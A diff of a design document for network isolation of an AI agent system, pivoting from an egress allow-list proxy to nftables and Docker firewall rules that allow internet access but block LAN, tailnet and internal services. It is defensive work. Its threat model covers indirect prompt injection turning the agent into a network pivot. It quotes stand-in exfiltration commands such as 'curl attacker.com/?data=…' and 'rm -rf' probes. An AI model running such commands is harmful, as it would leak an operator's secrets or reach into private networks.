@@ -1,156 +1,120 @@
-# Egress Lockdown + Autonomous Containment — Design
+# Network Isolation + Autonomous Containment — Design
 
-**Date:** 2026-07-15
+**Date:** 2026-07-15 (revised — pivoted from domain-allowlist to one-way network isolation)
 **Branch:** `feat/inbound-slack-voice`
 **Status:** Design — approved shape, pending spec review
-**Addresses:** security-audit items **H3** (sandbox egress allow-list unenforced) and **H1** (sandbox-off host code-exec), autonomous half only. Interactive H1 explicitly deferred.
+**Addresses:** security-audit items **H3** (unrestricted egress) and **H1** (sandbox-off host code-exec), autonomous half.
+
+## 0. Revision note
+
+An earlier version of this design proposed a deny-by-default **domain allow-list proxy**. That was the wrong target. The operator's requirement: **the agent needs open outbound internet for research/knowledge — any URL — but nothing should be able to reach *into* the internal network, and nothing external should reach *in*.** One-way: out to the internet, never into the LAN/tailnet/services. This revision replaces the allow-list proxy with a **network-scope firewall** (allow internet + loopback + the few needed internal paths; block the rest of the private network). The proxy module (`src/sandbox/proxy/`) is now dead code to be retired.
 
 ## 1. Problem
 
-The IronClaw box runs three separate container/sandbox subsystems, and network egress is unrestricted on every path that is actually live:
+The agent and its workers have **unrestricted network access in both directions relative to the internal network**:
+- **Host processes** (the ironclaw agent, all 6 stdio MCP servers incl. playwright, builtin `http`/`web_fetch`) run as uid `ironclaw` and can reach the LAN (`192.168.1.0/24`), the tailnet (`100.64.0.0/10`), pg, and sibling containers — not just the internet.
+- **Worker containers** (`ironclaw-jobs`) attach to a non-internal bridge with full outbound and can reach siblings/host services (partially mitigated: pg was moved to `ironclaw-data`).
 
-| Subsystem | Code | Egress control | Live? |
-|---|---|---|---|
-| `SandboxManager` + `ContainerRunner` | `src/sandbox/manager.rs`, `src/sandbox/container.rs`, `src/sandbox/proxy/` | **Yes** — allow-list proxy + `HTTP(S)_PROXY` injection | **No** — never constructed in production |
-| Engine-v2 per-project sandbox | `src/bridge/sandbox/lifecycle.rs` | No — default bridge, full egress | **No** — `engine_v2=false` live |
-| Orchestrator worker container | `src/orchestrator/job_manager.rs` | No — `ironclaw-jobs` net, full egress | **Yes** (autonomous jobs) |
-
-Consequences:
-- **H3:** The `ironclaw-jobs` network is `internal:false`; a worker container (and the host `shell` tool) has unrestricted outbound. The only host-side control is the IMDS substring block + `detect_command_injection` heuristics (`src/tools/builtin/shell.rs`). The complete, tested allow-list proxy in `src/sandbox/proxy/` (1,439 LOC) is orphaned — its sole consumer `SandboxManager` is never instantiated.
-- **H1 (autonomous half):** Today the C1 fix (`5df6f4f8` + `389459ff`) *blocks* `shell`/`write_file`/`read_file`/`list_dir`/`apply_patch` on the host for uncontained autonomous threads. Safe, but autonomous jobs cannot do real work. The built-but-dormant containment routing (`agent.autonomous_sandbox`, worker container) would let them run *contained* instead of *blocked* — but it has never been activated, and activating it before egress is locked would trade a blocked path for a contained-but-exfil-capable one.
+This makes the agent a **pivot point**: a prompt-injected agent could scan/reach LAN devices, tailnet peers, or internal services. That lateral reach — not internet access — is the exposure the operator cares about.
 
 ## 2. Goal
 
-Autonomous jobs run **robustly** (real shell/file/build work) inside a **hardened, egress-locked container** — "still does autonomous work, but within a secure environment." Interactive turns stay on-host for now (user is present; lower risk); interactive containment is a later phase.
+- **Open internet egress** for the agent and its tools (research/knowledge — any URL). Playwright, `http`/`web_fetch`, worker `curl`/`cargo`/`pip` all reach the internet freely.
+- **No reach into the internal network:** the agent (host + workers) cannot initiate connections to the LAN, the tailnet, pg (except the paths that legitimately need it), or sibling containers.
+- **No inbound:** nothing external reaches into the agent/network (already largely true — services are tailnet/loopback-bound, no funnel/tunnel; keep it that way).
+- **Localhost tools keep working:** Ollama (`127.0.0.1:11434`), pg (`127.0.0.1:5432`), and every loopback service stay reachable from the host agent. Stdio MCP servers (pipe transport) are unaffected.
 
 ## 3. Threat model
 
-Indirect prompt injection: content the agent ingests (web page, email, file, tool output) coerces a tool call in an autonomous/background context. Attacker-influenced execution must not be able to:
-- reach the host filesystem, the master key, or `~/.ironclaw/.env`;
-- reach arbitrary internet destinations (exfiltration);
-- silently widen its own network boundary.
+Indirect prompt injection turning the agent into a network pivot. The agent must not be able to initiate connections into the internal network (LAN/tailnet/siblings/services). Inbound stays closed.
 
-Out of scope: a malicious *operator*; kernel/hypervisor escape; supply-chain compromise of an allow-listed host.
+**Accepted residual (operator-confirmed):** open internet egress leaves an **internet-exfil path** (`curl attacker.com/?data=…`). This is consciously accepted in exchange for research utility, and mitigated at the **read layer**: the C1/SHEL fixes block autonomous file/secret reads, and there is no `secret_get` tool — so an injected *autonomous* agent cannot easily obtain secrets to exfil. Interactive host reads remain possible (Phase 3 / operator present).
 
-## 4. Core decision — one substrate
+Out of scope: malicious operator; kernel/hypervisor escape; supply-chain compromise of a reached internet host.
 
-Consolidate on the **orchestrator worker container** (the C1-hardened `ironclaw-worker:latest` image + `ironclaw-jobs` network + orchestrator bridge) as the single sandbox. Salvage the one asset it lacks — the egress allow-list proxy — by porting it onto this path. Do **not** revive `SandboxManager` as a second runtime and do **not** depend on the engine-v2 migration. After the proxy is ported and tested, retire the standalone `SandboxManager` runtime (delete `manager.rs`/`container.rs`; keep `proxy/` moved under the orchestrator).
+## 4. Mechanism decision — firewall, not proxy
 
-Rationale: the worker path is already live, hardened (`cap_drop:ALL`, `no-new-privileges`, non-root `1000:1000`, `/workspace`-only bind, tmpfs `/tmp`), and proven by C1. One containment model = least attack surface and least maintenance. The proxy is the only reusable part of the orphaned system.
+Enforce one-way isolation with a **kernel firewall**, applied at two layers, with a single consistent policy (*allow internet + loopback + explicitly-needed internal paths; drop the rest of the private ranges*):
+
+- **Host processes** → `nftables` owner-match on the `output` chain for uid `ironclaw`.
+- **Worker containers** → the `DOCKER-USER` chain (evaluated before Docker's own accept rules) matching the `ironclaw-jobs` subnet.
+
+This **replaces** the domain allow-list proxy entirely. `src/sandbox/proxy/`, `SandboxManager`, and `ContainerRunner` become dead code (retired in §9). No new Rust tools; the control is host configuration, reversible and testable independent of the binary.
+
+Private ranges to drop (destinations): `10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16`, `169.254.0.0/16` (link-local/IMDS), `100.64.0.0/10` (tailnet), and the tailnet IPv6 `fd7a:115c:a1e0::/48` + `fc00::/7` ULA + `fe80::/10`. Internet destinations (public IPs) are allowed by falling through.
 
 ## 5. Architecture
 
-### 5.1 Network isolation (hard floor)
-- Set the `ironclaw-jobs` network to `internal: true` at creation (`src/orchestrator/job_manager.rs` `ensure_network`, currently `CreateNetworkOptions { name, ..Default::default() }`). An internal network has no NAT to the outside → **no direct outbound** from workers. This is the hard floor: even if the proxy is misconfigured, workers cannot reach the internet directly.
-- **Validation gate (first task in Phase 1):** confirm a worker on an `internal:true` network can still reach a host-side listener via `host.docker.internal` (host-gateway). A prior probe proved reachability *without* `internal:true`; `internal:true` removes external NAT but retains the bridge's host-facing interface, so host-gateway *should* still route. If it does not, fall back to the **sidecar pattern**: run the proxy as a container attached to both `ironclaw-jobs` (internal) and a second non-internal `ironclaw-egress` network, bridging internal→external. The design supports either; the host-proxy form is preferred for simplicity.
+### 5.1 Host firewall (uid `ironclaw`)
+`nftables` inet table, `output` hook, matching `meta skuid ironclaw`:
+- **ACCEPT** loopback (`oif lo`, dest `127.0.0.0/8` + `::1`) — Ollama, pg, neo4j, voice, CUPS, the `127.0.0.53` DNS stub. **Keeps all localhost tools working.**
+- **ACCEPT** established/related.
+- **ACCEPT** the specific internal paths the agent legitimately needs (enumerate + pin): none beyond loopback are currently required for the host agent — pg and Ollama are loopback; the orchestrator is in-process. (If a tool later needs a specific LAN/tailnet host, add a single `daddr <ip> accept` above the drop.)
+- **DROP** the private ranges in §4 (this is the "no reach into the network" rule).
+- **ACCEPT** everything else (public internet) — research/knowledge.
+- **All MCP servers get open internet.** Because `playwright`, `trek`, `worldmonitor`, `vibe-trading`, `msb`, and `ocr` all run as uid-`ironclaw` children, they fall under this rule and reach the internet freely (trek's transit/data APIs, worldmonitor's feeds, playwright browsing, etc.). No per-server carve-out is needed — the model is *allow internet, block internal*, so any server hitting public APIs just works. The only thing they cannot do is reach *into* the LAN/tailnet/pg.
+- DNS note: the agent queries `127.0.0.53` (loopback → accepted). Upstream forwarding to `192.168.1.1`/`100.100.100.100` is done by `systemd-resolved` under a *different* uid, so the `ironclaw` drop does not affect it. No special DNS rule needed on the host.
 
-### 5.2 Egress proxy (allow-list, block mode)
-- Move `src/sandbox/proxy/` → `src/orchestrator/proxy/` (mechanical move; keep the `NetworkPolicyDecider` trait, `HttpProxy`, `NetworkProxyBuilder`, `allowlist.rs`, `policy.rs` intact). No behavior change in the move commit.
-- **One shared proxy** managed by the orchestrator (not per-job): started in `setup_orchestrator` (`src/main.rs:461`), bound to a host loopback/host-gateway port. Single-tenant box → a global allow-list is sufficient; per-job proxies add lifecycle complexity with no security gain here.
-- Inject `HTTP_PROXY`/`HTTPS_PROXY`/`http_proxy`/`https_proxy = http://host.docker.internal:<port>` into every worker container's env (`job_manager.rs` container `Config.env`). Template already exists in the orphaned `src/sandbox/container.rs:410-427`.
-- Proxy behavior: allow-listed host → forward (HTTP) / `CONNECT`-tunnel (HTTPS); non-allow-listed → **403**, recorded to the deny-log. This is the plan's "Task 6" but in **block** mode, not log-only.
+### 5.2 Worker firewall (`DOCKER-USER`, `ironclaw-jobs` subnet `172.21.0.0/16`)
+Workers keep a **non-internal** bridge (internet via NAT), with `DOCKER-USER` rules on `saddr 172.21.0.0/16`:
+- **ACCEPT** → the orchestrator only (`172.21.0.1:<orchestrator_port>`) — the one internal path workers need (LLM proxy + job coordination).
+- **DROP** → all other private ranges in §4 (pg, siblings, LAN, tailnet, host services).
+- **ACCEPT** → public internet (fall-through).
+- **DNS:** set workers' DNS to a **public resolver** (`--dns 1.1.1.1` / `--dns 8.8.8.8` in `ContainerJobConfig`), so container name resolution rides the allowed internet path rather than the host's LAN/tailnet forwarders. (`ironclaw-data` pg network is separate; workers are not attached to it.)
 
-### 5.3 Allow-list source & seed
-- Persisted allow-list in settings (`SandboxSettings`, `src/settings.rs`) as `egress_allowlist: Vec<String>` (domains / suffix matches), merged with the existing `SANDBOX_EXTRA_DOMAINS` env.
-- **Seed (broad, curated, block mode from day one):** `crates.io`, `static.crates.io`, `index.crates.io`, `github.com`, `codeload.github.com`, `objects.githubusercontent.com`, `raw.githubusercontent.com`, `pypi.org`, `files.pythonhosted.org`, `registry.npmjs.org`, `nodejs.org`, `deb.debian.org`, `security.debian.org`, `sh.rustup.rs`, `static.rust-lang.org`. (Refined during Phase 1 testing against real `cargo`/`npm`/`pip` runs.)
-- Decider matches on registrable-domain suffix (so `foo.github.com` ⊆ `github.com` only if explicitly intended — default is exact-host + explicit-suffix entries; no implicit wildcards).
+### 5.3 Loopback services preserved
+No change to how the agent reaches Ollama/pg/localhost tools — all loopback, all accepted (§5.1). Stdio MCP servers use pipes (no network), unaffected. This is the direct answer to "will localhost tools still work": **yes.**
 
-### 5.4 Deny-log
-- The proxy maintains a bounded in-memory ring buffer of deny events `{ host, port, count, first_seen, last_seen, job_id? }` (cap ~256 distinct hosts, aggregated by host). Exposed to the agent (§5.5) and via a `/status` field. Persistence to DB is a follow-up (in-memory is enough for the read-and-approve loop; survives within a process lifetime).
+### 5.4 No allow-list, no egress tools
+The domain allow-list, seed list, deny-log, `egress_log`, and `egress_allow_domain` are **removed from scope** — there is no list to curate when internet is open. (A lightweight *connection log* of blocked-internal attempts is an optional future add for visibility; not built now.)
 
-### 5.5 Two new tools
-
-**`egress_log` (read-only, no gate).** Returns the current deny-log (blocked hosts, counts, recency). `ApprovalRequirement::Never`, `requires_sanitization` on output. Lets the agent see exactly what its egress hit a wall on.
-
-**`egress_allow_domain` (write, human-approved).** Adds a domain to the persisted allow-list. `ApprovalRequirement::Always` — so:
-- **Interactive:** prompts the operator (one approval) before committing.
-- **Autonomous / uncontained:** **blocked** by the existing `is_blocked` floor (the C1 mechanism) — an injected autonomous job can *not* widen the boundary. It fails loudly, naming the denied domain, for the operator to approve and re-run.
-- Change is audited (`ActionRecord`), persisted to settings, and hot-applied to the running decider.
-
-This is the security-preserving answer to "can the agent manage its own allow-list?": **read freely, widen only by human decision.** The allow-list stays a real anti-exfil control.
-
-### 5.6 Host-side egress (the larger surface)
-
-The container path is the *smaller* slice. The agent brain and most tools run on the **host** as uid `ironclaw`, egressing freely via the LAN — bypassing the container network entirely:
-- **All MCP servers** (`playwright`, `msb`, `ocr`, `vibe-trading`, `worldmonitor`, `trek`) run as host children of the ironclaw process. `browser_navigate` can reach any URL → exfil via URL params, or ingest attacker content.
-- **Builtin `http` / `web_fetch` tools** make in-process host calls.
-- **Interactive `shell`** runs on the host (Phase 3 / Tier B).
-
-Two tiers close this:
-
-**Tier A — route host tool egress through the same allow-list proxy (Phase 1, voluntary).**
-- Inject `HTTP_PROXY`/`HTTPS_PROXY = http://<jobs-gateway>:<port>` + `NO_PROXY=localhost,127.0.0.1,::1` into every MCP stdio server spawn (`src/tools/mcp/factory.rs:65`, merged into the `env` map before `spawn_stdio`).
-- Configure the builtin `http`/`web_fetch` reqwest client (`src/tools/builtin/http.rs:231`) with `.proxy(reqwest::Proxy::all(endpoint))` + a `NO_PROXY` for loopback.
-- Chromium/playwright honor `HTTP_PROXY`, so a non-allow-listed `browser_navigate` gets a `403`. **Fail-closed:** if the proxy is down, the pointed-at endpoint refuses → no egress.
-- **Rollout note:** forcing MCP servers through the allow-list may break ones that hit un-seeded domains (`worldmonitor`, `trek`, `vibe-trading`). Expected — they fail loudly, the domain lands in `egress_log`, the operator approves via `egress_allow_domain`. Seed those domains up front where known.
-- **Limit:** voluntary. A raw host `shell curl` that unsets `HTTP_PROXY` still egresses. Tier B closes that.
-
-**Tier B — tamper-proof kernel floor (Phase 1.5).** See Phase 1.5 below.
-
-**Deterministic endpoint:** use a fixed `SANDBOX_EGRESS_PROXY_PORT` (not port 0) so the endpoint `http://<jobs-gateway>:<port>` is knowable before the proxy starts and can be injected into MCP spawns + http clients regardless of startup ordering. The gateway IP is reachable from both host processes and `ironclaw-jobs` containers, and is not LAN-routable (not exposed).
+### 5.5 Reversibility & fail-safe
+The firewall is applied via an idempotent, snapshotted script (systemd-managed ruleset). Bring-up: snapshot current ruleset → apply → smoke-test (agent LLM call, an internet fetch, pg, a *blocked* LAN probe) → auto-rollback on any smoke failure. A dedicated management allowance ensures the operator is never locked out (SSH/tailnet management paths are inbound, not uid-`ironclaw` output, so unaffected — but verified explicitly).
 
 ## 6. Phasing
 
-### Phase 1 — Egress lockdown (H3)
-Build + test entirely against **manual worker runs** (no autonomous flip yet → no exfil window).
-1. Validate `internal:true` + host-gateway reachability (§5.1); pick host-proxy vs sidecar.
-2. Move `proxy/` under orchestrator (no-behavior-change commit).
-3. `ensure_network` → `internal:true`.
-4. Start shared proxy in `setup_orchestrator`; inject `HTTP(S)_PROXY` into worker env.
-5. `egress_allowlist` setting + seed + `SANDBOX_EXTRA_DOMAINS` merge; wire decider.
-6. `egress_log` + `egress_allow_domain` tools (gating per §5.5).
-7. Deny-log ring buffer + `/status` field.
-
-**Exit criteria:** a manually-launched worker on the internal network — (a) `curl https://crates.io` → 200 through the proxy; (b) `curl https://attacker.example` → 403 + deny-log entry; (c) direct `curl` bypassing the proxy env → connection refused/timeout (internal net enforced); (d) `egress_allow_domain` blocked in an autonomous context, approved in interactive.
+### Phase 1 — Network isolation firewall
+1. Author the host `nftables` ruleset (uid `ironclaw` output policy, §5.1) + the `DOCKER-USER` worker rules (§5.2), idempotent, systemd-loaded, snapshot/rollback wrapper.
+2. Set worker DNS to a public resolver in `ContainerJobConfig` (code, TDD — the only source change in Phase 1).
+3. Smoke matrix: host agent reaches internet ✓ + Ollama/pg ✓ + LAN probe blocked ✓ + tailnet probe blocked ✓; a manually-run worker reaches internet ✓ + orchestrator ✓ + pg blocked ✓ + LAN blocked ✓.
+**Exit:** one-way isolation verified live; no localhost/DNS regressions.
 
 ### Phase 2 — Activate autonomous containment (H1 autonomous half)
-1. Flip `agent.autonomous_sandbox=true` (config/DB), orchestrator present ⇒ `Containerize`.
-2. End-to-end smoke: dispatch an autonomous job → runs in `ironclaw-worker` → completes → returns; observe `docker logs`.
-3. Containment probe: an autonomous `rm -rf`/read attempt cannot reach host FS, master key, `.env`, or docker socket (re-run the C1 probe under the live flag).
-4. Egress probe: the contained job cannot exfil (Phase 1 lock holds inside the real autonomous path).
+1. Flip `agent.autonomous_sandbox=true`; autonomous jobs run in the hardened worker (contained FS/exec) **and** network-isolated by Phase 1.
+2. Smoke: job → worker → completion; containment probe (`rm -rf` can't reach host FS/master-key/socket); network probe (worker can't reach pg/LAN/tailnet, can reach internet + orchestrator).
+**Exit:** autonomous jobs do real, contained, network-isolated work; `H9` reaper confirmed active.
 
-**Exit criteria:** autonomous job does real contained work; host FS + secrets invisible; egress denied except allow-list; `H9` hung-worker reaper confirmed active.
+### Phase 3 — Interactive fs/exec containment (H1 interactive half) — **DEFERRED**
+Route the six side-effecting tools through the worker for interactive turns; fix the `app.rs` registration gate. (Interactive *network* isolation is already covered by Phase 1's host firewall — an interactive shell also runs as uid `ironclaw` and is blocked from internal.)
 
-### Phase 1.5 — Tamper-proof host egress floor (Tier B)
-Make host egress unbypassable, not merely cooperative:
-1. Run the allow-list proxy under a dedicated uid `ironclaw-egress` (separate service/process) that *is* permitted outbound.
-2. `nftables` owner-match on the `output` chain: for uid `ironclaw`, `drop` all outbound except → loopback (Ollama `127.0.0.1:11434`, pg `127.0.0.1:5432`), DNS (`53`), and the proxy listen address:port; allow uid `ironclaw-egress` out.
-3. Result: playwright, MCP, `http`/`web_fetch`, and raw `shell curl` alike physically cannot egress except through the allow-list — regardless of `HTTP_PROXY` cooperation. Also covers interactive `shell` without waiting for Phase 3.
-4. Careful, reversible bring-up (this is a host firewall): snapshot ruleset, apply, smoke-test (agent LLM call, an allowed fetch, pg, a denied fetch), rollback on any break. Guard against locking out the box's own management paths.
+## 7. Error handling & fail-safe
+- **Firewall bring-up:** snapshot → apply → smoke → auto-rollback; never leave a half-applied ruleset. Idempotent (re-applies cleanly).
+- **Lockout guard:** verify inbound management (SSH `:22`/`:2222`, tailnet gateway) is unaffected before persisting.
+- **Worker DNS:** if the public resolver is unreachable, workers fail name resolution loudly (fail-closed for that job), not silently fall back to LAN.
 
-**Exit criteria:** with `HTTP_PROXY` unset, a host `curl https://attacker.example` from uid `ironclaw` is dropped at the kernel; `curl` to an allow-listed host via the proxy succeeds; Ollama/pg/DNS unaffected.
+## 8. Testing
+- **Code (TDD):** `ContainerJobConfig` public-DNS injection — unit test asserts `--dns` set; caller-level test that the container create spec carries it.
+- **Firewall (integration/manual, Docker + host):** the §6 smoke matrices as scripted assertions; a container on `172.21.0.0/16` proving internet-yes / orchestrator-yes / pg-no / LAN-no; host uid-`ironclaw` proving internet-yes / loopback-yes / LAN-no / tailnet-no.
+- **Phase 2:** job → worker → completion + containment + network probes.
 
-### Phase 3 — Interactive containment (H1 interactive half) — **DEFERRED**
-Not in this spec. Would route the six side-effecting tools through the worker for interactive turns and fix the `app.rs` registration gate so `sandbox.enabled=true` contains rather than removes tools. (Tier B already covers the interactive `shell` *egress* even before Phase 3 lands the *filesystem/exec* containment.)
+## 9. Retirement / cleanup (dead code)
+This model makes the entire proxy/sandbox-manager stack dead:
+- Delete `src/sandbox/proxy/` (whole module), `src/sandbox/manager.rs`, `src/sandbox/container.rs`.
+- Remove the `ShellTool::with_sandbox` / `execute_sandboxed` seam (host shell uses `execute_direct`; network is governed by the firewall now).
+- Keep `src/sandbox/config.rs` only if still referenced (else delete); keep the orchestrator worker path.
+- Grep-guided (only delete provably-unused); update `CLAUDE.md` + `src/tools/README.md`.
 
-## 7. Error handling & fail-closed
-- **Proxy down / not started:** with `internal:true`, workers have no direct outbound, so a missing proxy = egress simply fails (fail-closed by construction). The orchestrator logs loudly and refuses to mark itself egress-ready.
-- **Allow-list write race:** setting update + decider hot-apply is a persist-then-reload; snapshot-and-rollback on reload failure (per `.claude/rules/error-handling.md`).
-- **Channel-edge:** proxy 403s and deny reasons never leak internal paths/DSNs to user output; redacted per the error-boundary rule.
-
-## 8. Testing (TDD, per phase)
-- **Proxy unit:** allow/deny decisions, suffix matching, `CONNECT` tunnel, 403 body redaction (extend existing `proxy/` tests).
-- **Tool caller-level (per `.claude/rules/testing.md`):** drive `egress_allow_domain` through the dispatcher — assert `Always` gate fires, autonomous context blocks, interactive approves, settings persist, decider updates. Drive `egress_log` for read-only shape.
-- **Integration (`--features integration`):** worker-on-internal-net egress matrix (allow 200 / deny 403 / direct-bypass refused). Requires Docker.
-- **Phase 2 integration:** job → worker → completion; containment + egress probes.
-
-## 9. Config / wire additions
-- `SandboxSettings.egress_allowlist: Vec<String>` (default = seed). `SandboxSettings` already has `enabled`, `policy`, `image`, extra-domains plumbing.
-- Env: reuse `SANDBOX_EXTRA_DOMAINS`; add `SANDBOX_EGRESS_PROXY_PORT` (default fixed loopback/host-gateway port).
-- `agent.autonomous_sandbox` (exists) flipped in Phase 2.
-- No new wire-unstable enums; allow-list is `Vec<String>` (boundary format).
-
-## 10. Retirement / cleanup
-After Phase 1 exit criteria pass: delete `src/sandbox/manager.rs` + `src/sandbox/container.rs` (the orphaned runtime), keep the proxy under `src/orchestrator/proxy/`, and remove the now-dead `ShellTool::with_sandbox` seam if nothing else uses it. Grep for references; update `CLAUDE.md` (the "Engine v2 Per-Project Sandbox" and sandbox sections) and `src/tools/README.md`.
+## 10. Related finding (separate item, not this plan)
+**LAN-exposed inbound listeners** — `worldmonitor` `0.0.0.0:3300`, `trek` `0.0.0.0:3100`, plus `:3000`/`:5001`/`:2222`. These are the *inbound* half of "nothing reaches back in" — reachable from the LAN. Rebind to loopback/tailnet or firewall inbound. **This is independent of their outbound internet access** — e.g. trek keeps full internet egress (§5.1); only its inbound `:3100` LAN listener is the exposure. Tracked separately from the agent-egress work.
 
 ## 11. Out of scope
-- Interactive tool *filesystem/exec* containment (Phase 3). Interactive `shell` *egress* is covered by Tier B (Phase 1.5).
-- Per-job credential injection through the proxy (proxy supports it; not wired here).
-- Deny-log DB persistence (in-memory for v1).
-- H5 (master-key placement), H8 (off-host backup) — separate items.
+- Interactive fs/exec containment (Phase 3).
+- Internet-exfil prevention (consciously accepted residual, §3).
+- The LAN-inbound listeners (§10 — separate item).
+- H5 (master-key placement), H8 (off-host backup).
 
 ## 12. Risks
-- **`internal:true` host-gateway reachability** — the one real unknown; Phase 1 task 1 validates, sidecar fallback documented.
-- **Allow-list breakage** of real builds — mitigated by broad seed + loud deny-log + one-click approved additions.
-- **OOM on release builds** — one serialized build per phase on the box; no parallel compiles.
-- **Behavioral drift in the proxy move** — move commit asserts "no behavior change"; tests move with it.
+- **Over-broad drop breaks a legit path.** Mitigate: enumerate needed internal paths (currently just loopback for host, orchestrator for workers), snapshot/smoke/rollback bring-up, add narrow `daddr` exceptions if a real need surfaces.
+- **Worker DNS.** Public resolver required (§5.2); verified in smoke.
+- **`172.16.0.0/12` blanket drop vs docker.** Workers need `172.21.0.1` (orchestrator) — explicitly accepted above the drop; the drop covers other `172.x`. Host agent doesn't reach docker subnets directly (loopback published ports), so the host drop is safe — verified in smoke.
+- **nftables vs existing rules.** Docker manages its own iptables; use `DOCKER-USER` (Docker-sanctioned) for worker rules and a separate `inet` table for the host owner-match to avoid clobbering Docker's chains.
